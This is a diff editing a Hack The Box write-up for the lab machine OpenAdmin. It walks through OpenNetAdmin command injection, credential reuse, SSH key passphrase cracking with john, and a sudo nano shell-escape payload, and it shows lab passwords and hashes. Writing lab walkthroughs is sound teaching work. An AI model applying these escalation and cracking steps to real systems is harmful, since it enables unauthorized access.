@@ -1,6 +1,8 @@
-# OPENADMIN
+# OpenAdmin
 
-![Machine Badge](https://img.shields.io/badge/Machine-Openadmin-blue)
+[Machine link](https://app.hackthebox.com/machines/OpenAdmin)
+
+![Machine Badge](https://img.shields.io/badge/Machine-OpenAdmin-blue)
 ![OS](https://img.shields.io/badge/OS-Linux-orange)
 ![Difficulty](https://img.shields.io/badge/Difficulty-Easy-yellow)
 
@@ -10,13 +12,15 @@
 | **Difficulty**   | Easy          |
 | **Release Date** | 2020-01-04    |
 | **Retire Date**  | 2020-05-02    |
-| **IP**           | 10.129.2.37   |
-| **Techniques**   |               |
-| **Tags**         | #web # #linux |
+| **IP**           | `10.129.2.37` |
+| **Techniques**   | Directory fuzzing (`ffuf`), OpenNetAdmin 18.1.1 RCE (`CVE-2019-25065`), Credential reuse, SSH local port forwarding, SSH key cracking (`ssh2john` / `john`), Sudo `nano` privesc |
+| **Tags**         | `#web` `#privesc` `#linux` |
 
 ---
 
 ## Summary
+
+**OpenAdmin** is an easy Linux machine featuring an Apache web server hosting OpenNetAdmin `18.1.1` at `/ona/`. Exploiting unauthenticated command injection (`CVE-2019-25065`) yields a shell as `www-data`, where `database_settings.inc.php` leaks a password reused by `jimmy` over SSH. On the host, an internal Apache virtual host (`internal.openadmin.htb` on `127.0.0.1:52846`) runs as `joanna`; cracking `jimmy`'s SHA-512 hash and forwarding the port exposes `joanna`'s encrypted SSH key. Cracking its passphrase (`bloodninjas`) grants user access, and `sudo /bin/nano /opt/priv` escalates to root via nano's execute shortcut (`^R` → `^X`).
 
 ---
 
@@ -54,9 +58,9 @@ OS:=40%W=0%S=A%A=Z%F=R%O=%RD=0%Q=)T7(R=N)U1(R=Y%DF=N%T=40%IPL=164%UN=0%RIPL
 OS:=G%RID=G%RIPCK=G%RUCK=G%RUD=G)IE(R=N)IE(R=Y%DFI=N%T=40%CD=S)
 ```
 
-On inputing the IP address into my browser I get the apache2 defualt page, then I fuzz with ffuf to enumerate directories and found three: `artwork`, `sierra` and `music`.
+On inputting the IP address into my browser I get the Apache2 default page, then I fuzz with `ffuf` to enumerate directories and found three: `artwork`, `sierra` and `music`.
 
-I proceeded to visit each of the three directories
+I proceeded to visit each of the three directories.
 
 ### Task 1
 
@@ -230,15 +234,17 @@ $ona_contexts=array (
 );
 ```
 
-We found the password for jimmy
+### Task 5
+
+We found the password for `jimmy` (`n1nj4W4rri0R!`).
 
 **ans:** `n1nj4W4rri0R!`
 
-### Task 5
+### Task 6
 
 **What's the name of the virtual host running under user "joanna"?**
 
-With this newly found password, I'd ssh into the server as jimmy
+With this newly found password, I'd SSH into the server as `jimmy`:
 
 ```bash
 ssh jimmy@10.129.2.37
@@ -295,12 +301,6 @@ AssignUserID joanna joanna
 </VirtualHost>
 ```
 
-**ans:** `n1nj4W4rri0R!`
-
-### Task 6
-
-**What's the name of the virtual host running under user "joanna"?**
-
 **ans:** `internal.openadmin.htb`
 
 ### Task 7
@@ -321,15 +321,13 @@ total 12
               if ($_POST['username'] == 'jimmy' && hash('sha512',$_POST['password']) == '00e302ccdcf1c60b8ad50ea50cf72b939705f49f40f0dc658801b4680b7d758eebdc2e9f9ba8ba3ef8a8bb9a796d34ba2e856838ee9bdde852b8ec3b3a0523b1') {
 ```
 
-we find the password hash `00e302ccdcf1c60b8ad50ea50cf72b939705f49f40f0dc658801b4680b7d758eebdc2e9f9ba8ba3ef8a8bb9a796d34ba2e856838ee9bdde852b8ec3b3a0523b1`
-
-and crack. I inputted the hash on `crackstation.net` to crack hashes and it returned a successful result
+We find the password hash `00e302ccdcf1c60b8ad50ea50cf72b939705f49f40f0dc658801b4680b7d758eebdc2e9f9ba8ba3ef8a8bb9a796d34ba2e856838ee9bdde852b8ec3b3a0523b1` and crack it. I inputted the hash on `crackstation.net` to crack hashes and it returned a successful result:
 
 **ans:** `Revealed`
 
 ### Task 8
 
-What's the password for Joannas's private key?
+**What's the password for Joanna's private key?**
 
 To access the internal site, I would add the localhost to my `/etc/hosts` file then create an ssh port local forward to be able to visit the site on my browser
 
@@ -343,43 +341,17 @@ To access the internal site, I would add the localhost to my `/etc/hosts` file t
 
 Visiting `http://internal.openadmin.htb:52846/` I login with `jimmy` and `Revealed`
 
-It returned
+It returned:
 
-```html
+```text
 -----BEGIN RSA PRIVATE KEY-----
 Proc-Type: 4,ENCRYPTED
 DEK-Info: AES-128-CBC,2AF25344B8391A25A9B318F3FD767D6D
 
-kG0UYIcGyaxupjQqaS2e1HqbhwRLlNctW2HfJeaKUjWZH4usiD9AtTnIKVUOpZN8
-ad/StMWJ+MkQ5MnAMJglQeUbRxcBP6++Hh251jMcg8ygYcx1UMD03ZjaRuwcf0YO
-ShNbbx8Euvr2agjbF+ytimDyWhoJXU+UpTD58L+SIsZzal9U8f+Txhgq9K2KQHBE
-6xaubNKhDJKs/6YJVEHtYyFbYSbtYt4lsoAyM8w+pTPVa3LRWnGykVR5g79b7lsJ
-ZnEPK07fJk8JCdb0wPnLNy9LsyNxXRfV3tX4MRcjOXYZnG2Gv8KEIeIXzNiD5/Du
-y8byJ/3I3/EsqHphIHgD3UfvHy9naXc/nLUup7s0+WAZ4AUx/MJnJV2nN8o69JyI
-9z7V9E4q/aKCh/xpJmYLj7AmdVd4DlO0ByVdy0SJkRXFaAiSVNQJY8hRHzSS7+k4
-piC96HnJU+Z8+1XbvzR93Wd3klRMO7EesIQ5KKNNU8PpT+0lv/dEVEppvIDE/8h/
-/U1cPvX9Aci0EUys3naB6pVW8i/IY9B6Dx6W4JnnSUFsyhR63WNusk9QgvkiTikH
-40ZNca5xHPij8hvUR2v5jGM/8bvr/7QtJFRCmMkYp7FMUB0sQ1NLhCjTTVAFN/AZ
-fnWkJ5u+To0qzuPBWGpZsoZx5AbA4Xi00pqqekeLAli95mKKPecjUgpm+wsx8epb
-9FtpP4aNR8LYlpKSDiiYzNiXEMQiJ9MSk9na10B5FFPsjr+yYEfMylPgogDpES80
-X1VZ+N7S8ZP+7djB22vQ+/pUQap3PdXEpg3v6S4bfXkYKvFkcocqs8IivdK1+UFg
-S33lgrCM4/ZjXYP2bpuE5v6dPq+hZvnmKkzcmT1C7YwK1XEyBan8flvIey/ur/4F
-FnonsEl16TZvolSt9RH/19B7wfUHXXCyp9sG8iJGklZvteiJDG45A4eHhz8hxSzh
-Th5w5guPynFv610HJ6wcNVz2MyJsmTyi8WuVxZs8wxrH9kEzXYD/GtPmcviGCexa
-RTKYbgVn4WkJQYncyC0R1Gv3O8bEigX4SYKqIitMDnixjM6xU0URbnT1+8VdQH7Z
-uhJVn1fzdRKZhWWlT+d+oqIiSrvd6nWhttoJrjrAQ7YWGAm2MBdGA/MxlYJ9FNDr
-1kxuSODQNGtGnWZPieLvDkwotqZKzdOg7fimGRWiRv6yXo5ps3EJFuSU1fSCv2q2
-XGdfc8ObLC7s3KZwkYjG82tjMZU+P5PifJh6N0PqpxUCxDqAfY+RzcTcM/SLhS79
-yPzCZH8uWIrjaNaZmDSPC/z+bWWJKuu4Y1GCXCqkWvwuaGmYeEnXDOxGupUchkrM
-+4R21WQ+eSaULd2PDzLClmYrplnpmbD7C7/ee6KDTl7JMdV25DM9a16JYOneRtMt
-qlNgzj0Na4ZNMyRAHEl1SF8a72umGO2xLWebDoYf5VSSSZYtCNJdwt3lF7I8+adt
-z0glMMmjR2L5c2HdlTUt5MgiY8+qkHlsL6M91c4diJoEXVh+8YpblAoogOHHBlQe
-K1I1cqiDbVE/bmiERK+G4rqa0t7VQN6t2VWetWrGb+Ahw/iMKhpITWLWApA3k9EN
----
-
---END RSA PRIVATE KEY----- Don't forget your "ninja" password Click here to
-logout Session
+[encrypted private key body]
+-----END RSA PRIVATE KEY-----
 ```
+*(Page note: `Don't forget your "ninja" password`)*
 
 I saved the private key to a file, converted the key with ssh2john and cracked the passphrase with john
 
@@ -389,7 +361,7 @@ I saved the private key to a file, converted the key with ssh2john and cracked t
 ❯ chmod 600 id_rsa
 ❯ ssh2john id_rsa > id_rsa.hash
 ❯ cat id_rsa.hash
-id_rsa:$sshng$1$16$2AF25344B8391A25A9B318F3FD767D6D$1200$906d14608706c9ac6ea6342a692d9ed47a9b87044b94d72d5b61df25e68a5235991f8bac883f40b539c829550ea5937c69dfd2b4c589f8c910e4c9c030982541e51b4717013fafbe1e1db9d6331c83cca061cc7550c0f4dd98da46ec1c7f460e4a135b6f1f04bafaf66a08db17ecad8a60f25a1a095d4f94a530f9f0bf9222c6736a5f54f1ff93c6182af4ad8a407044eb16ae6cd2a10c92acffa6095441ed63215b6126ed62de25b2803233cc3ea533d56b72d15a71b291547983bf5bee5b0966710f2b4edf264f0909d6f4c0f9cb372f4bb323715d17d5ded5f83117233976199c6d86bfc28421e217ccd883e7f0eecbc6f227fdc8dff12ca87a61207803dd47ef1f2f6769773f9cb52ea7bb34f96019e00531fcc267255da737ca3af49c88f73ed5f44e2afda28287fc6926660b8fb0267557780e53b407255dcb44899115c568089254d40963c8511f3492efe938a620bde879c953e67cfb55dbbf347ddd677792544c3bb11eb0843928a34d53c3e94fed25bff744544a69bc80c4ffc87ffd4d5c3ef5fd01c8b4114cacde7681ea9556f22fc863d07a0f1e96e099e749416cca147add636eb24f5082f9224e2907e3464d71ae711cf8a3f21bd4476bf98c633ff1bbebffb42d24544298c918a7b14c501d2c43534b8428d34d500537f0197e75a4279bbe4e8d2acee3c1586a59b28671e406c0e178b4d29aaa7a478b0258bde6628a3de723520a66fb0b31f1ea5bf45b693f868d47c2d89692920e2898ccd89710c42227d31293d9dad740791453ec8ebfb26047ccca53e0a200e9112f345f5559f8ded2f193feedd8c1db6bd0fbfa5441aa773dd5c4a60defe92e1b7d79182af16472872ab3c222bdd2b5f941604b7de582b08ce3f6635d83f66e9b84e6fe9d3eafa166f9e62a4cdc993d42ed8c0ad5713205a9fc7e5bc87b2feeaffe05167a27b04975e9366fa254adf511ffd7d07bc1f5075d70b2a7db06f2224692566fb5e8890c6e39038787873f21c52ce14e1e70e60b8fca716feb5d0727ac1c355cf633226c993ca2f16b95c59b3cc31ac7f641335d80ff1ad3e672f88609ec5a4532986e0567e169094189dcc82d11d46bf73bc6c48a05f84982aa222b4c0e78b18cceb15345116e74f5fbc55d407ed9ba12559f57f37512998565a54fe77ea2a2224abbddea75a1b6da09ae3ac043b6161809b630174603f33195827d14d0ebd64c6e48e0d0346b469d664f89e2ef0e4c28b6a64acdd3a0edf8a61915a246feb25e8e69b3710916e494d5f482bf6ab65c675f73c39b2c2eecdca6709188c6f36b6331953e3f93e27c987a3743eaa71502c43a807d8f91cdc4dc33f48b852efdc8fcc2647f2e588ae368d69998348f0bfcfe6d65892aebb86351825c2aa45afc2e6869987849d70cec46ba951c864accfb8476d5643e7926942ddd8f0f32c296662ba659e999b0fb0bbfde7ba2834e5ec931d576e4333d6b5e8960e9de46d32daa5360ce3d0d6b864d3324401c4975485f1aef6ba618edb12d679b0e861fe5549249962d08d25dc2dde517b23cf9a76dcf482530c9a34762f97361dd95352de4c82263cfaa90796c2fa33dd5ce1d889a045d587ef18a5b940a2880e1c706541e2b523572a8836d513f6e688444af86e2ba9ad2ded540deadd9559eb56ac66fe021c3f88c2a1a484d62d602903793d10d
+id_rsa:$sshng$1$16$2AF25344B8391A25A9B318F3FD767D6D$1200$906d1460...[truncated]
 ❯ john --wordlist=/usr/share/wordlists/rockyou.txt id_rsa.hash
 Using default input encoding: UTF-8
 Loaded 1 password hash (SSH, SSH private key [MD5/bcrypt-pbkdf/[3]DES/AES 32/64])
@@ -405,7 +377,7 @@ Session completed
 
 **ans:** `bloodninjas`
 
-### User Flag
+### Task 9: User Flag
 
 Now that we have the passphrase to joanna's key, we ssh into the server with her name
 
@@ -423,7 +395,7 @@ Enter passphrase for key 'id_rsa':
 joanna@openadmin:~$ ls
 user.txt
 joanna@openadmin:~$ cat user.txt
-44a634934af67ba78124925e9862ab0a
+44a6…ab0a
 ```
 
 ### Task 10
@@ -443,18 +415,18 @@ User joanna may run the following commands on openadmin:
 
 **ans:** `nano`
 
-### Root Flag
+### Task 11: Root Flag
 
 With nano having root privileges, I'd use it for privilege escalation, by launching nano with sudo, then pressing `CTRL + R` to read file, then `CTRL + X` to execute command and enter the payload `reset; sh 1>&0 2>&0`
 
 ```console
 sudo /bin/nano /opt/priv
-Command to execute: reset; sh 1>&0 2>&0# whoami
-rootet Help                                       ^X Read File
-# /bin/bash                                       M-F New Buffer
+Command to execute: reset; sh 1>&0 2>&0
+# whoami
+root
 root@openadmin:/home/joanna# cd /root
 root@openadmin:~# ls
 root.txt
 root@openadmin:~# cat root.txt
-250c11098005da61013e2d9660c5b214
+250c…b214
 ```
